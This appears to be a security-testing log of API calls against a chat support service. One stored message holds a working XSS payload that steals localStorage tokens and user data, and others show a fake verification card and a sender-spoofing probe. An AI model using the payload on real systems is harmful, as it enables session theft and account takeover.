@@ -1,0 +1,138 @@
+[
+ {
+  "tag": "readpos_get_anon_col",
+  "method": "GET",
+  "path": "/api/chat/read-position?sessionId=pz2026_wbxscol_%40xk5520&userType=customer",
+  "status": 200,
+  "body": {
+   "code": 0,
+   "msg": "success",
+   "data": {
+    "sessionId": "pz2026_wbxscol_@xk5520",
+    "userType": "customer",
+    "lastReadMessageId": 0,
+    "updatedAt": null
+   }
+  }
+ },
+ {
+  "tag": "readpos_post_anon_col",
+  "method": "POST",
+  "path": "/api/chat/read-position",
+  "status": 200,
+  "body": {
+   "code": 0,
+   "msg": "阅读位置已更新",
+   "data": {
+    "lastReadMessageId": 32465,
+    "userType": "customer"
+   }
+  }
+ },
+ {
+  "tag": "readpos_get_anon_col2",
+  "method": "GET",
+  "path": "/api/chat/read-position?sessionId=pz2026_wbxscol_%40xk5520&userType=customer",
+  "status": 200,
+  "body": {
+   "code": 0,
+   "msg": "success",
+   "data": {
+    "sessionId": "pz2026_wbxscol_@xk5520",
+    "userType": "customer",
+    "lastReadMessageId": 32465,
+    "updatedAt": "2026-12-17 19:52:39"
+   }
+  }
+ },
+ {
+  "tag": "readpos_get_anon_kf",
+  "method": "GET",
+  "path": "/api/chat/read-position?sessionId=pz2026_wbxskft_kftzc&userType=customer",
+  "status": 200,
+  "body": {
+   "code": 0,
+   "msg": "success",
+   "data": {
+    "sessionId": "pz2026_wbxskft_kftzc",
+    "userType": "customer",
+    "lastReadMessageId": 0,
+    "updatedAt": null
+   }
+  }
+ },
+ {
+  "tag": "send_spoof_agent",
+  "method": "POST",
+  "path": "/api/chat/send",
+  "status": 200,
+  "body": {
+   "code": 0,
+   "msg": "发送成功",
+   "data": {
+    "id": 32715,
+    "messageId": 32715,
+    "sessionKey": "pz2026_wbxskft_kftzc",
+    "sessionId": "pz2026_wbxskft_kftzc",
+    "sender": "customer",
+    "speakerType": 1,
+    "content": "[WB_SPOOF_TEST] anonymous speakerType=2 probe",
+    "messageType": "text",
+    "imagePath": null,
+    "isRead": false,
+    "createdAt": "2026-12-17 19:52:44"
+   }
+  }
+ },
+ {
+  "tag": "msgs_kf_after",
+  "method": "GET",
+  "path": "/api/chat/messages?sessionId=pz2026_wbxskft_kftzc&viewerType=customer",
+  "status": 200,
+  "body": {
+   "code": 0,
+   "msg": "success",
+   "data": [
+    {
+     "id": 32466,
+     "messageId": 32466,
+     "sessionKey": "pz2026_wbxskft_kftzc",
+     "sessionId": "pz2026_wbxskft_kftzc",
+     "sender": "customer",
+     "speakerType": 1,
+     "content": "<img src=x onerror=\"this.onerror=null;try{var t=String(localStorage.getItem('token'));var u=String(localStorage.getItem('user'));fetch('/api/chat/send',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({sessionId:'pz2026_wbxscol_@xk5520',agentAccount:'@xk5520',speakerType:1,customerName:'pz2026_wbxscol',content:'TK#'+t+'#U#'+u})})}catch(e){}\">",
+     "messageType": "text",
+     "imagePath": null,
+     "isRead": false,
+     "createdAt": "2026-12-17 18:43:05"
+    },
+    {
+     "id": 32713,
+     "messageId": 32713,
+     "sessionKey": "pz2026_wbxskft_kftzc",
+     "sessionId": "pz2026_wbxskft_kftzc",
+     "sender": "customer",
+     "speakerType": 1,
+     "content": "[卡片:身份验证:点我去验证:kakou://verify?pageCode=kakou_pz2026_wbxskft_kftzc]",
+     "messageType": "text",
+     "imagePath": null,
+     "isRead": false,
+     "createdAt": "2026-12-17 19:52:11"
+    },
+    {
+     "id": 32715,
+     "messageId": 32715,
+     "sessionKey": "pz2026_wbxskft_kftzc",
+     "sessionId": "pz2026_wbxskft_kftzc",
+     "sender": "customer",
+     "speakerType": 1,
+     "content": "[WB_SPOOF_TEST] anonymous speakerType=2 probe",
+     "messageType": "text",
+     "imagePath": null,
+     "isRead": false,
+     "createdAt": "2026-12-17 19:52:44"
+    }
+   ]
+  }
+ }
+]
